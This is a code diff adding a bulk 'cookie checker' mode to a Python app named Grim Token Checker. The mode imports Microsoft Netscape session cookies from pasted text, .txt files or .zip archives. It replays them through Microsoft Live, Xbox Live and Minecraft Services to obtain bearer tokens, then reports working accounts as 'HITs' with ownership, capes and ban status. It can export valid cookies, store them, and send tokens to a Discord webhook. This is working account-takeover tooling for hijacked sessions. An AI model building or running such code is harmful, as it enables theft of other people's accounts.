@@ -28,14 +28,16 @@ import time
 import urllib.error
 import urllib.parse
 import urllib.request
+import zipfile
 import zlib
+from http.cookiejar import Cookie, CookieJar
 from concurrent.futures import ThreadPoolExecutor, as_completed
 
 import flet as ft
 
 # ===================== CONFIGURATION =====================
 APP_TITLE = "Grim Token Checker"
-APP_SUBTITLE = "v7.4 Pro Edition"
+APP_SUBTITLE = "v7.4 Token × Cookie"
 APP_VERSION = "7.4.0"
 APP_BUILD_NUMBER = 15
 
@@ -64,6 +66,7 @@ RETRY_DELAY_SECONDS = 2.5
 
 # Persistent Storage Keys (v4/v5 keys preserved for seamless in-place updates)
 STORAGE_KEY_VAULT_ENC = "grim_vault_enc_v4"
+STORAGE_KEY_COOKIE_VAULT_ENC = "grim_cookie_vault_enc_v74"
 STORAGE_KEY_WEBHOOK_ENC = "grim_webhook_enc_v4"
 STORAGE_KEY_DONUT_KEY_ENC = "grim_donut_key_enc_v6"
 STORAGE_KEY_DONUT_POOL_ENC = "grim_donut_pool_enc_v61"
@@ -129,11 +132,11 @@ DEVELOPER_SUPPORT_DISCLOSURE = (
 WHATS_NEW_UPDATES = [
     {
         "version": "v7.4.0",
-        "title": "Clean 1-Line Export Hits, Concurrent Bulk Engine, Pause/Resume & Android Save Fix",
+        "title": "Full MC Cookie Checker Mode, 1-Line Export Hits & Pro Concurrent Bulk Engine",
         "date": "27 Dec 2026",
         "is_new": True,
         "description": (
-            "Added strict 1-token-per-line Export Hits in Bulk Check (pure valid tokens only, zero extra text) "
+            "Added full Minecraft Netscape Cookie Checker mode accessible from the 3-line drawer menu (Switch to Cookie Checker / Switch to Token Checker) with Single Cookie Check, Bulk Cookie Check (multi-.txt & .zip import), Cookie Ban Check, Encrypted Saved Cookies Vault, and Valid Cookies .zip export. Also added strict 1-token-per-line Export Hits in Bulk Check (pure valid tokens only, zero extra text) "
             "plus one-tap Copy Hits, separate Full Report export, and Saved Vault 1-line token export. "
             "Upgraded Multi Token Check to a multi-threaded worker pool with Fast Mode, live CPM & ETA, "
             "Pause/Resume, Dedupe, Retry Failed, Result Filters (All / Hits / Capes / Failed), live search, "
@@ -210,6 +213,7 @@ WHATS_NEW_UPDATES = [
 
 KEY_FEATURES_LIST = [
     ("Single Account Check", "Dedicated single-account authorization, profile, capes & Donut stats."),
+    ("MC Cookie Checker Mode", "Switch via the 3-line menu to check Microsoft Netscape cookies (Single, Bulk .txt/.zip, Ban Check & Vault)."),
     ("Clean 1-Line Export Hits", "Exports valid bulk hits strictly 1 token per line with zero extra text, plus Copy Hits & Full Report."),
     ("Pro Multi Token Engine", "Concurrent workers, Fast Mode, live CPM/ETA, Pause/Resume, Dedupe, Retry Failed, Filters & Auto-Save."),
     ("Ban Check", "Independent live Java Edition handshakes for Hypixel, DonutSMP & custom IPs."),
@@ -1426,6 +1430,422 @@ def save_text_to_local_fallback(filename, text_data):
     return None, str(last_err or "No writable export folder available")
 
 
+
+# ===================== MINECRAFT NETSCAPE COOKIE CHECKER ENGINE =====================
+MS_LIVE_OAUTH_URLS = [
+    (
+        "https://login.live.com/oauth20_authorize.srf?"
+        "client_id=00000000402b5328&response_type=token"
+        "&scope=service::user.auth.xboxlive.com::MBI_SSL"
+        "&redirect_uri=https://login.live.com/oauth20_desktop.srf"
+    ),
+    (
+        "https://login.live.com/oauth20_authorize.srf?"
+        "client_id=00000000441cc96b&response_type=token"
+        "&scope=service::user.auth.xboxlive.com::MBI_SSL"
+        "&redirect_uri=https://login.live.com/oauth20_desktop.srf"
+    ),
+]
+XBL_AUTH_URL = "https://user.auth.xboxlive.com/user/authenticate"
+XSTS_AUTH_URL = "https://xsts.auth.xboxlive.com/xsts/authorize"
+MC_XBOX_LOGIN_URL = "https://api.minecraftservices.com/authentication/login_with_xbox"
+MC_ENTITLEMENTS_URL = "https://api.minecraftservices.com/entitlements/mcstore"
+
+
+def parse_netscape_cookies(raw_text):
+    """Parse Netscape tab-separated (or whitespace-separated / JSON) cookie text.
+
+    Returns (cookies_list, meta_dict).
+    """
+    text = (raw_text or "").strip()
+    if not text:
+        return [], {"email": "", "locale": "", "country": "", "has_auth": False, "count": 0}
+
+    cookies = []
+    if text.startswith("[") and text.endswith("]"):
+        try:
+            arr = json.loads(text)
+            if isinstance(arr, list):
+                for c in arr:
+                    if isinstance(c, dict) and c.get("name") and c.get("domain"):
+                        dom = str(c["domain"]).strip()
+                        cookies.append({
+                            "domain": dom,
+                            "flag": dom.startswith("."),
+                            "path": str(c.get("path") or "/"),
+                            "secure": bool(c.get("secure", True)),
+                            "expires": int(float(c.get("expirationDate") or c.get("expires") or 0) or 0),
+                            "name": str(c["name"]).strip(),
+                            "value": str(c.get("value") or "").strip(),
+                        })
+        except Exception:
+            pass
+
+    if not cookies:
+        for raw_line in text.splitlines():
+            line = raw_line.strip()
+            if not line:
+                continue
+            if line.startswith("#HttpOnly_"):
+                line = line[len("#HttpOnly_"):]
+            elif line.startswith("#"):
+                continue
+
+            parts = line.split("\t")
+            if len(parts) < 7:
+                parts = re.split(r"\s+", line, maxsplit=6)
+            if len(parts) < 7:
+                continue
+
+            dom, flag_s, path_s, sec_s, exp_s, name_s, val_s = parts[:7]
+            dom = dom.strip()
+            name_s = name_s.strip()
+            val_s = val_s.strip()
+            if not dom or not name_s:
+                continue
+            try:
+                exp_int = int(float(exp_s.strip())) if exp_s.strip() else 0
+            except ValueError:
+                exp_int = 0
+            cookies.append({
+                "domain": dom,
+                "flag": flag_s.strip().upper() == "TRUE",
+                "path": path_s.strip() or "/",
+                "secure": sec_s.strip().upper() == "TRUE",
+                "expires": exp_int,
+                "name": name_s,
+                "value": val_s,
+            })
+
+    email = ""
+    locale = ""
+    country = ""
+    auth_names = {"__Host-MSAAUTHP", "WLSSC", "MSPAuth", "SDIDC", "JSHP", "RPSSecAuth"}
+    has_auth = False
+
+    for c in cookies:
+        nm = c["name"]
+        val = c["value"]
+        if nm in auth_names and val and val.lower() != "disabled":
+            has_auth = True
+        if nm == "MSPPre" and not email:
+            dec = urllib.parse.unquote(val)
+            m_em = re.search(r"[A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\.[A-Za-z]{2,}", dec)
+            if m_em:
+                email = m_em.group(0)
+        elif nm == "JSHP" and not email:
+            dec = urllib.parse.unquote(val)
+            m_em = re.search(r"[A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\.[A-Za-z]{2,}", dec)
+            if m_em:
+                email = m_em.group(0)
+        elif nm == "mkt" and not locale:
+            locale = val
+        elif nm == "MSCC" and not country:
+            m_cc = re.search(r"-([A-Z]{2})$", val)
+            if m_cc:
+                country = m_cc.group(1)
+
+    return cookies, {
+        "email": email,
+        "locale": locale,
+        "country": country,
+        "has_auth": has_auth,
+        "count": len(cookies),
+    }
+
+
+def split_bulk_cookie_blocks(raw_text, default_label="Pasted Cookie"):
+    """Split pasted text containing 1 or more Netscape cookie blocks into a list of queue dicts."""
+    text = (raw_text or "").strip()
+    if not text:
+        return []
+
+    if re.search(r"(?m)^(?:={3,}|-{5,}|#{3,})\s*$", text):
+        raw_blocks = re.split(r"(?m)^(?:={3,}|-{5,}|#{3,})\s*$", text)
+    elif len(re.findall(r"(?im)^#\s*Netscape HTTP Cookie File", text)) > 1:
+        raw_blocks = re.split(r"(?im)(?=^#\s*Netscape HTTP Cookie File)", text)
+    else:
+        raw_blocks = [text]
+
+    out = []
+    seen_hashes = set()
+    for idx, blk in enumerate(raw_blocks, 1):
+        b = blk.strip()
+        if not b:
+            continue
+        cks, meta = parse_netscape_cookies(b)
+        if not cks:
+            continue
+        sig = hashlib.sha256(b.encode("utf-8", errors="ignore")).hexdigest()[:16]
+        if sig in seen_hashes:
+            continue
+        seen_hashes.add(sig)
+        lbl = meta.get("email") or f"{default_label} #{idx}"
+        out.append({"label": lbl, "raw_cookie": b, "email": meta.get("email", ""), "cookie_count": len(cks)})
+    return out
+
+
+def _build_cookie_jar(cookies_list):
+    jar = CookieJar()
+    for c in cookies_list:
+        dom = c["domain"]
+        dom_dot = dom.startswith(".")
+        ck = Cookie(
+            version=0,
+            name=c["name"],
+            value=c["value"],
+            port=None,
+            port_specified=False,
+            domain=dom,
+            domain_specified=True,
+            domain_initial_dot=dom_dot,
+            path=c["path"] or "/",
+            path_specified=True,
+            secure=bool(c["secure"]),
+            expires=c["expires"] if c["expires"] > 0 else None,
+            discard=False,
+            comment=None,
+            comment_url=None,
+            rest={},
+            rfc2109=False,
+        )
+        jar.set_cookie(ck)
+    return jar
+
+
+class _TokenCaptureRedirectHandler(urllib.request.HTTPRedirectHandler):
+    def __init__(self):
+        super().__init__()
+        self.captured_location = ""
+
+    def redirect_request(self, req, fp, code, msg, headers, newurl):
+        if "access_token=" in (newurl or ""):
+            self.captured_location = newurl
+            return None
+        return super().redirect_request(req, fp, code, msg, headers, newurl)
+
+
+def _extract_access_token_from_url(url_str):
+    if not url_str:
+        return ""
+    m = re.search(r"[#?&]access_token=([^&]+)", url_str)
+    if m:
+        return urllib.parse.unquote(m.group(1))
+    return ""
+
+
+def _post_json_req(url, payload, headers=None):
+    hdrs = {
+        "Content-Type": "application/json",
+        "Accept": "application/json",
+        "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/126.0.0.0 Safari/537.36",
+    }
+    if headers:
+        hdrs.update(headers)
+    data = json.dumps(payload).encode("utf-8")
+    return _http_request(url, headers=hdrs, data=data, method="POST")
+
+
+def _fetch_mc_ownership(mc_token):
+    try:
+        st, body = _http_request(
+            MC_ENTITLEMENTS_URL,
+            headers={"Authorization": f"Bearer {mc_token}", "Accept": "application/json"},
+        )
+        if st == 200:
+            items = json.loads(body).get("items") or []
+            names = [str(it.get("name") or "") for it in items if isinstance(it, dict)]
+            has_java = any("minecraft" in n.lower() for n in names)
+            if any("gamepass" in n.lower() for n in names):
+                return "Game Pass"
+            if has_java:
+                return "Java Owned"
+            return "No License"
+    except Exception:
+        pass
+    return "Verified"
+
+
+def authenticate_mc_cookie(raw_cookie_text):
+    """Authenticate Microsoft Netscape cookie -> Xbox Live -> XSTS -> Minecraft Bearer Token."""
+    cookies, meta = parse_netscape_cookies(raw_cookie_text)
+    if not cookies:
+        raise LoginError("Invalid cookie format. Expected Netscape tab-separated Microsoft cookies.")
+
+    jar = _build_cookie_jar(cookies)
+    redir_handler = _TokenCaptureRedirectHandler()
+    opener = urllib.request.build_opener(
+        urllib.request.HTTPCookieProcessor(jar),
+        urllib.request.HTTPSHandler(context=SSL_CONTEXT),
+        redir_handler,
+    )
+    browser_headers = {
+        "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.0.0 Safari/537.36",
+        "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
+        "Accept-Language": "en-US,en;q=0.9",
+    }
+
+    rps_token = ""
+    last_err = "Cookie expired or missing Microsoft login session."
+
+    for oauth_url in MS_LIVE_OAUTH_URLS:
+        redir_handler.captured_location = ""
+        try:
+            req = urllib.request.Request(oauth_url, headers=browser_headers)
+            with opener.open(req, timeout=TIMEOUT_SECONDS) as resp:
+                final_url = resp.geturl() or ""
+                body = resp.read().decode("utf-8", errors="replace")
+            rps_token = _extract_access_token_from_url(redir_handler.captured_location) or _extract_access_token_from_url(final_url)
+
+            if not rps_token and body:
+                m_act = re.search(r'<form[^>]+action="([^"]+)"', body, re.I)
+                if m_act:
+                    form_url = m_act.group(1).replace("&amp;", "&")
+                    inputs = re.findall(r'<input[^>]+name="([^"]+)"[^>]*value="([^"]*)"', body, re.I)
+                    if inputs and ("live.com" in form_url or "xboxlive.com" in form_url):
+                        form_data = urllib.parse.urlencode(inputs).encode("utf-8")
+                        req2 = urllib.request.Request(form_url, data=form_data, headers={**browser_headers, "Content-Type": "application/x-www-form-urlencoded"})
+                        try:
+                            with opener.open(req2, timeout=TIMEOUT_SECONDS) as resp2:
+                                u2 = resp2.geturl() or ""
+                            rps_token = _extract_access_token_from_url(redir_handler.captured_location) or _extract_access_token_from_url(u2)
+                        except urllib.error.HTTPError:
+                            rps_token = _extract_access_token_from_url(redir_handler.captured_location)
+        except urllib.error.HTTPError as herr:
+            rps_token = _extract_access_token_from_url(redir_handler.captured_location)
+            if not rps_token and herr.headers:
+                rps_token = _extract_access_token_from_url(herr.headers.get("Location") or "")
+            if not rps_token:
+                last_err = f"Microsoft Live HTTP {herr.code}"
+        except Exception as exc:
+            rps_token = _extract_access_token_from_url(redir_handler.captured_location)
+            if not rps_token:
+                last_err = f"Microsoft Live error: {exc}"
+
+        if rps_token:
+            break
+
+    if not rps_token:
+        raise LoginError(f"Cookie dead / expired ({last_err}).")
+
+    xbl_token = ""
+    uhs = ""
+    for prefix in ("t=", "d="):
+        st, body = _post_json_req(
+            XBL_AUTH_URL,
+            {
+                "Properties": {
+                    "AuthMethod": "RPS",
+                    "SiteName": "user.auth.xboxlive.com",
+                    "RpsTicket": f"{prefix}{rps_token}",
+                },
+                "RelyingParty": "http://auth.xboxlive.com",
+                "TokenType": "JWT",
+            },
+        )
+        if st == 200:
+            try:
+                j = json.loads(body)
+                xbl_token = j.get("Token") or ""
+                uhs = (j.get("DisplayClaims") or {}).get("xui", [{}])[0].get("uhs", "")
+                if xbl_token and uhs:
+                    break
+            except Exception:
+                pass
+
+    if not xbl_token or not uhs:
+        raise LoginError("Xbox Live authentication failed (cookie session revoked).")
+
+    st, body = _post_json_req(
+        XSTS_AUTH_URL,
+        {
+            "Properties": {
+                "SandboxId": "RETAIL",
+                "UserTokens": [xbl_token],
+            },
+            "RelyingParty": "rp://api.minecraftservices.com/",
+            "TokenType": "JWT",
+        },
+    )
+    if st != 200:
+        try:
+            err_j = json.loads(body)
+            xerr = int(err_j.get("XErr", 0) or 0)
+            if xerr == 2148916233:
+                raise LoginError("No Xbox profile linked to this Microsoft account.")
+            if xerr == 2148916238:
+                raise LoginError("Child account requires family consent on Xbox.")
+            if xerr == 2148916235:
+                raise LoginError("Xbox Live unavailable in this account's region.")
+        except LoginError:
+            raise
+        except Exception:
+            pass
+        raise LoginError(f"XSTS auth failed (HTTP {st}).")
+
+    try:
+        xsts_token = json.loads(body)["Token"]
+    except Exception:
+        raise LoginError("XSTS returned invalid token payload.")
+
+    st, body = _post_json_req(
+        MC_XBOX_LOGIN_URL,
+        {"identityToken": f"XBL3.0 x={uhs};{xsts_token}"},
+    )
+    if st != 200:
+        raise LoginError(f"Minecraft Services login failed (HTTP {st}).")
+    try:
+        mc_token = json.loads(body)["access_token"]
+    except Exception:
+        raise LoginError("Minecraft Services did not return access_token.")
+
+    name, uuid_str, capes = fetch_profile(mc_token)
+    ownership = _fetch_mc_ownership(mc_token)
+
+    return {
+        "token": mc_token,
+        "name": name,
+        "uuid": uuid_str,
+        "capes": capes,
+        "email": meta.get("email") or "Hidden",
+        "country": meta.get("country") or "—",
+        "locale": meta.get("locale") or "—",
+        "ownership": ownership,
+        "cookie_count": meta.get("count", len(cookies)),
+    }
+
+
+def export_valid_cookies_zip(results_list, filename="valid_cookies.zip"):
+    hits = [r for r in (results_list or []) if isinstance(r, dict) and r.get("ok") and r.get("raw_cookie")]
+    if not hits:
+        return None, "No valid cookies to export."
+    candidates = [
+        "/storage/emulated/0/Download/GrimTokenChecker",
+        "/sdcard/Download/GrimTokenChecker",
+        os.path.join(os.path.expanduser("~"), "Downloads", "GrimTokenChecker"),
+        os.path.join(os.path.expanduser("~"), "GrimTokenChecker_Exports"),
+        os.path.join(os.getcwd(), "exports"),
+    ]
+    last_err = None
+    for folder in candidates:
+        try:
+            os.makedirs(folder, exist_ok=True)
+            out_path = os.path.join(folder, filename)
+            with zipfile.ZipFile(out_path, "w", zipfile.ZIP_DEFLATED) as zf:
+                seen_names = set()
+                for idx, h in enumerate(hits, 1):
+                    base = _sanitize_filename(h.get("name") or f"cookie_{idx}")
+                    fn = f"{base}.txt"
+                    if fn in seen_names:
+                        fn = f"{base}_{idx}.txt"
+                    seen_names.add(fn)
+                    zf.writestr(fn, h["raw_cookie"])
+            return out_path, None
+        except Exception as err:
+            last_err = err
+    return None, str(last_err or "Could not write zip file.")
+
+
 # ===================== GLASSMORPHISM FLET APPLICATION =====================
 def main(page: ft.Page):
     page.title = f"{APP_TITLE} - {APP_SUBTITLE}"
@@ -1507,6 +1927,7 @@ def main(page: ft.Page):
         storage_set(STORAGE_KEY_EMOJIS, cv2_emojis)
 
     saved_tokens = []
+    saved_cookies = []
     webhook_cfg = {"url": ""}
     donut_pool = {
         "official_keys": [],
@@ -1516,7 +1937,7 @@ def main(page: ft.Page):
     }
 
     def load_encrypted_data():
-        nonlocal saved_tokens
+        nonlocal saved_tokens, saved_cookies
         enc_vault = storage_get(STORAGE_KEY_VAULT_ENC)
         if enc_vault:
             dec = decrypt_secret_json(enc_vault, sec_state["vault_key"], default=[])
@@ -1530,6 +1951,10 @@ def main(page: ft.Page):
             else:
                 saved_tokens = []
 
+        enc_ck = storage_get(STORAGE_KEY_COOKIE_VAULT_ENC)
+        if enc_ck:
+            dec_ck = decrypt_secret_json(enc_ck, sec_state["vault_key"], default=[])
+            saved_cookies = dec_ck if isinstance(dec_ck, list) else []
         enc_wh = storage_get(STORAGE_KEY_WEBHOOK_ENC)
         if enc_wh:
             dec_wh = decrypt_secret_json(enc_wh, sec_state["vault_key"], default={})
@@ -1558,6 +1983,9 @@ def main(page: ft.Page):
     def persist_saved_tokens():
         storage_set(STORAGE_KEY_VAULT_ENC, encrypt_secret_json(saved_tokens, sec_state["vault_key"]))
 
+    def persist_saved_cookies():
+        storage_set(STORAGE_KEY_COOKIE_VAULT_ENC, encrypt_secret_json(saved_cookies, sec_state["vault_key"]))
+
     def persist_webhook_url():
         storage_set(STORAGE_KEY_WEBHOOK_ENC, encrypt_secret_json({"url": webhook_cfg["url"]}, sec_state["vault_key"]))
 
@@ -1571,7 +1999,43 @@ def main(page: ft.Page):
         load_encrypted_data()
 
     # ---------- Active Session & Navigation State ----------
+    app_mode = {"mode": "token"}  # "token" | "cookie"
     nav_state = {"index": 0}  # 0=Single, 1=Multi, 2=Bans, 3=Saved, 4=Settings, 5=Info
+    cookie_vault_state = {"category": "ALL", "query": ""}
+    cookie_session = {
+        "raw_cookie": "",
+        "token": None,
+        "name": None,
+        "uuid": None,
+        "email": "—",
+        "ownership": "—",
+        "country": "—",
+        "capes": [],
+        "donut": {"available": False, "money_fmt": "Unavailable", "shards_fmt": "—"},
+        "status": "No Cookie Loaded",
+        "busy": False,
+        "msg": "",
+        "ok": None,
+    }
+    cookie_multi_state = {
+        "active": False,
+        "paused": False,
+        "cancel": False,
+        "processed": 0,
+        "total": 0,
+        "success": 0,
+        "failed": 0,
+        "queue": [],
+        "results": [],
+        "all_results": [],
+        "filter_mode": "all",
+        "search_query": "",
+        "started_at": 0.0,
+        "last_autosave": "",
+        "file_label": "No cookie files loaded • Import .txt (multi-select), .zip archive, or paste below",
+        "status_msg": "Ready for bulk MC cookie check.",
+        "raw_input": "",
+    }
     vault_state = {"category": "ALL", "query": ""}
     multi_state = {
         "active": False,
@@ -1770,6 +2234,87 @@ def main(page: ft.Page):
         persist_saved_tokens()
         return False
 
+    def upsert_saved_cookie(entry):
+        for i, item in enumerate(saved_cookies):
+            if item.get("uuid") == entry.get("uuid") and entry.get("uuid"):
+                saved_cookies[i] = entry
+                persist_saved_cookies()
+                return True
+        saved_cookies.insert(0, entry)
+        persist_saved_cookies()
+        return False
+
+    def on_single_cookie_picked(e: ft.FilePickerResultEvent):
+        if not e.files:
+            return
+        fpath = getattr(e.files[0], "path", None)
+        if not fpath:
+            toast("Could not read cookie file path.", "#DC2626")
+            return
+        try:
+            with open(fpath, "r", encoding="utf-8", errors="replace") as fh:
+                content = fh.read()
+            cks, meta = parse_netscape_cookies(content)
+            cookie_session["raw_cookie"] = content
+            cookie_session["msg"] = f"Loaded {e.files[0].name} ({len(cks)} cookies" + (f" • {meta['email']}" if meta.get("email") else "") + ")"
+            cookie_session["ok"] = None
+            render_active_screen()
+            toast(f"Imported cookie file ({len(cks)} cookies)!", "#059669")
+        except Exception as err:
+            toast(f"Cookie file error: {err}", "#DC2626")
+
+    def on_bulk_cookies_picked(e: ft.FilePickerResultEvent):
+        if not e.files:
+            return
+        loaded = []
+        for fobj in e.files:
+            fpath = getattr(fobj, "path", None)
+            if not fpath:
+                continue
+            try:
+                if fpath.lower().endswith(".zip"):
+                    with zipfile.ZipFile(fpath, "r") as zf:
+                        for name_in_zip in zf.namelist():
+                            if name_in_zip.endswith("/") or not name_in_zip.lower().endswith(".txt"):
+                                continue
+                            try:
+                                raw_c = zf.read(name_in_zip).decode("utf-8", errors="replace")
+                                cks, meta = parse_netscape_cookies(raw_c)
+                                if cks:
+                                    loaded.append({
+                                        "label": os.path.basename(name_in_zip),
+                                        "raw_cookie": raw_c,
+                                        "email": meta.get("email", ""),
+                                        "cookie_count": len(cks),
+                                    })
+                            except Exception:
+                                continue
+                else:
+                    with open(fpath, "r", encoding="utf-8", errors="replace") as fh:
+                        raw_c = fh.read()
+                    blocks = split_bulk_cookie_blocks(raw_c, default_label=os.path.basename(fpath))
+                    loaded.extend(blocks)
+            except Exception as err:
+                toast(f"Read error ({fobj.name}): {err}", "#DC2626")
+
+        if not loaded:
+            toast("No valid Netscape cookies found in selected file(s).", "#D97706")
+            return
+
+        existing_sigs = {hashlib.sha256(x["raw_cookie"].encode("utf-8", errors="ignore")).hexdigest()[:16] for x in cookie_multi_state["queue"]}
+        added_cnt = 0
+        for item in loaded:
+            sig = hashlib.sha256(item["raw_cookie"].encode("utf-8", errors="ignore")).hexdigest()[:16]
+            if sig not in existing_sigs:
+                existing_sigs.add(sig)
+                cookie_multi_state["queue"].append(item)
+                added_cnt += 1
+
+        cookie_multi_state["total"] = len(cookie_multi_state["queue"])
+        cookie_multi_state["file_label"] = f"Loaded {len(cookie_multi_state['queue'])} cookie file(s) ready to check (+{added_cnt} new)"
+        render_active_screen()
+        toast(f"Imported {added_cnt} cookie(s)!", "#059669")
+
     # ---------- File Pickers (Bulk .txt import & capes.txt export) ----------
     def on_bulk_file_picked(e: ft.FilePickerResultEvent):
         if not e.files:
@@ -1814,7 +2359,9 @@ def main(page: ft.Page):
 
     bulk_picker = ft.FilePicker(on_result=on_bulk_file_picked)
     generic_saver = ft.FilePicker(on_result=on_generic_save_picked)
-    page.overlay.extend([bulk_picker, generic_saver])
+    single_cookie_picker = ft.FilePicker(on_result=on_single_cookie_picked)
+    bulk_cookie_picker = ft.FilePicker(on_result=on_bulk_cookies_picked)
+    page.overlay.extend([bulk_picker, generic_saver, single_cookie_picker, bulk_cookie_picker])
 
     def trigger_text_export(text_data, label, filename, copy_to_clip=True):
         if not (text_data or "").strip():
@@ -2273,6 +2820,376 @@ def main(page: ft.Page):
         threading.Thread(target=_worker, daemon=True).start()
 
     # ===================== SCREEN BUILDERS =====================
+    # ---------- Cookie Checker Core Actions ----------
+    def save_current_cookie_to_vault(silent=False):
+        if not cookie_session["token"] or not cookie_session["name"]:
+            if not silent:
+                toast("Check a valid cookie first to save it.", "#D97706")
+            return
+        hyp = session["results"]["Hypixel"]
+        don = session["results"]["DonutSMP"]
+        entry = {
+            "name": cookie_session["name"],
+            "uuid": cookie_session["uuid"],
+            "email": cookie_session["email"],
+            "ownership": cookie_session["ownership"],
+            "token": cookie_session["token"],
+            "raw_cookie": cookie_session["raw_cookie"],
+            "capes": list(cookie_session["capes"]),
+            "donut_money": cookie_session["donut"].get("money_fmt", "Unavailable"),
+            "donut_shards": cookie_session["donut"].get("shards_fmt", "—"),
+            "hypixel_tag": hyp[0],
+            "hypixel_detail": hyp[1],
+            "donut_tag": don[0],
+            "donut_detail": don[1],
+            "saved_at": time.strftime("%d %b • %I:%M %p"),
+        }
+        updated = upsert_saved_cookie(entry)
+        if not silent:
+            toast(f"{'Updated' if updated else 'Saved'} {cookie_session['name']} in Cookie Vault!", "#059669")
+
+    def run_single_cookie_check(full_pipeline=False):
+        if cookie_session["busy"]:
+            return
+        raw_ck = (cookie_session["raw_cookie"] or "").strip()
+        if not raw_ck:
+            toast("Paste Microsoft Netscape cookies or import a .txt file first.", "#D97706")
+            return
+
+        cookie_session["busy"] = True
+        cookie_session["ok"] = None
+        cookie_session["msg"] = "Authenticating Microsoft cookie → Xbox Live → Minecraft..."
+        render_active_screen()
+
+        def _worker():
+            try:
+                res = authenticate_mc_cookie(raw_ck)
+                mc_tok = res["token"]
+                name = res["name"]
+                uuid_str = res["uuid"]
+                capes = res["capes"]
+
+                cookie_session["msg"] = f"Authenticated {name}! Fetching DonutSMP stats..."
+                render_active_screen()
+                donut_info = fetch_donut_stats(name, donut_pool)
+
+                cookie_session.update({
+                    "token": mc_tok,
+                    "name": name,
+                    "uuid": uuid_str,
+                    "email": res["email"],
+                    "ownership": res["ownership"],
+                    "country": res["country"],
+                    "capes": capes,
+                    "donut": donut_info,
+                    "status": f"Valid ({res['ownership']})",
+                    "ok": True,
+                    "msg": f"HIT • {name} ({res['ownership']}) • {len(capes)} cape(s) • Donut: {donut_info['money_fmt']}",
+                })
+                session.update({
+                    "token": mc_tok,
+                    "name": name,
+                    "uuid": uuid_str,
+                    "capes": list(capes),
+                    "donut": donut_info,
+                    "status": "Authorized (Cookie)",
+                    "results": {
+                        "Hypixel": ("IDLE", "Run Ban Check to test Hypixel.", "—", "—"),
+                        "DonutSMP": ("IDLE", "Run Ban Check to test DonutSMP.", "—", "—"),
+                        "Custom": session["results"]["Custom"],
+                    },
+                })
+                render_shell_header()
+                render_active_screen()
+
+                if full_pipeline:
+                    cookie_session["msg"] = "Running live Hypixel & DonutSMP ban checks..."
+                    render_active_screen()
+                    for label, host, port in DEFAULT_SERVERS:
+                        tag, detail, proto, meta = smart_check_server(label, host, port, name, uuid_str, mc_tok)
+                        session["results"][label] = (tag, detail, str(proto), meta.get("version_name", "—"))
+                    cookie_session["msg"] = f"Full cookie + ban check completed for {name}!"
+
+                if app_settings["auto_save_full"]:
+                    save_current_cookie_to_vault(silent=True)
+
+                if app_settings["webhook_enabled"] and webhook_cfg["url"]:
+                    send_discord_cv2_webhook(
+                        webhook_cfg["url"],
+                        category="Cookie Check + Bans" if full_pipeline else "Single Cookie Check",
+                        display_name=name,
+                        account_id=uuid_str,
+                        token=mc_tok,
+                        account_status=f"Valid Cookie ({res['ownership']})",
+                        hypixel_res=session["results"]["Hypixel"] if full_pipeline else None,
+                        donut_res=session["results"]["DonutSMP"] if full_pipeline else None,
+                        capes=capes,
+                        donut_stats=donut_info,
+                        emojis=cv2_emojis,
+                        attach_token_file=app_settings["attach_token_file"],
+                    )
+                toast(f"Cookie HIT: {name} ({res['ownership']})!", "#059669")
+            except LoginError as err:
+                cookie_session["ok"] = False
+                cookie_session["status"] = "Dead / Invalid"
+                cookie_session["msg"] = scrub_secrets(str(err), [raw_ck])
+                toast(cookie_session["msg"], "#DC2626")
+            except Exception as err:
+                cookie_session["ok"] = False
+                cookie_session["status"] = "Error"
+                cookie_session["msg"] = f"Cookie error: {scrub_secrets(str(err), [raw_ck])}"
+                toast(cookie_session["msg"], "#DC2626")
+            finally:
+                cookie_session["busy"] = False
+                render_shell_header()
+                render_active_screen()
+
+        threading.Thread(target=_worker, daemon=True).start()
+
+    def run_bulk_cookie_check(e=None):
+        if cookie_multi_state["active"]:
+            toast("Bulk cookie check is already running.", "#D97706")
+            return
+
+        work_items = list(cookie_multi_state.get("queue") or [])
+        if (cookie_multi_state.get("raw_input") or "").strip():
+            pasted_blocks = split_bulk_cookie_blocks(cookie_multi_state["raw_input"], default_label="Pasted Cookie")
+            seen_s = {hashlib.sha256(x["raw_cookie"].encode("utf-8", errors="ignore")).hexdigest()[:16] for x in work_items}
+            for pb in pasted_blocks:
+                sig = hashlib.sha256(pb["raw_cookie"].encode("utf-8", errors="ignore")).hexdigest()[:16]
+                if sig not in seen_s:
+                    seen_s.add(sig)
+                    work_items.append(pb)
+
+        if not work_items:
+            toast("Import cookie .txt/.zip files or paste Netscape cookies first.", "#D97706")
+            return
+
+        cookie_multi_state.update({
+            "active": True,
+            "paused": False,
+            "cancel": False,
+            "processed": 0,
+            "total": len(work_items),
+            "success": 0,
+            "failed": 0,
+            "results": [],
+            "all_results": [],
+            "started_at": time.time(),
+            "last_autosave": "",
+            "status_msg": f"Checking 0 / {len(work_items)} cookies...",
+        })
+        render_active_screen()
+
+        def _worker():
+            try:
+                workers = max(1, min(12, int(app_settings.get("bulk_workers", 3) or 3)))
+                fast_mode = bool(app_settings.get("bulk_fast_mode", False))
+                lock = threading.Lock()
+                last_ui_ts = [0.0]
+
+                def _record(item):
+                    if item is None:
+                        return
+                    now_ts = time.time()
+                    should_render = False
+                    with lock:
+                        cookie_multi_state["processed"] += 1
+                        if item["ok"]:
+                            cookie_multi_state["success"] += 1
+                        else:
+                            cookie_multi_state["failed"] += 1
+                        cookie_multi_state["all_results"].append(item)
+                        cookie_multi_state["results"].insert(0, item)
+                        if len(cookie_multi_state["results"]) > 200:
+                            cookie_multi_state["results"].pop()
+                        elapsed = max(0.1, now_ts - cookie_multi_state["started_at"])
+                        cpm = int((cookie_multi_state["processed"] / elapsed) * 60)
+                        rem = max(0, len(work_items) - cookie_multi_state["processed"])
+                        eta_s = int(rem / (cookie_multi_state["processed"] / elapsed)) if cookie_multi_state["processed"] > 0 else 0
+                        eta_txt = f"{eta_s // 60}m {eta_s % 60}s" if eta_s >= 60 else f"{eta_s}s"
+                        ptag = " [PAUSED]" if cookie_multi_state["paused"] else ""
+                        cookie_multi_state["status_msg"] = (
+                            f"[{cookie_multi_state['processed']}/{len(work_items)}]{ptag} "
